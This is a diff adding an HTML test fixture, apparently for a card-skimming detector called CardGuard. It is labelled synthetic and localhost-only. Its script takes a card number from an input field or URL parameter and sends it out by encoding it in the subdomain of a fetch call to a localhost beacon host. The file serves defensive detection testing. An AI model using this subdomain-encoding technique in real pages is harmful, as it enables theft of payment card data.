@@ -1,0 +1,26 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B15 (T15). Technique: PAN encoded in a
+     DNS subdomain. Contained to localhost DNS by the harness host-resolver:
+     http://cc.<pan>.localhost:8080/beacon resolves to 127.0.0.1. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T15 subdomain encoding</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        void fetch(`http://cc.${pan}.localhost:8080/beacon`, {
+          mode: "no-cors",
+          headers: { "x-cardguard-channel": "t15" },
+        });
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
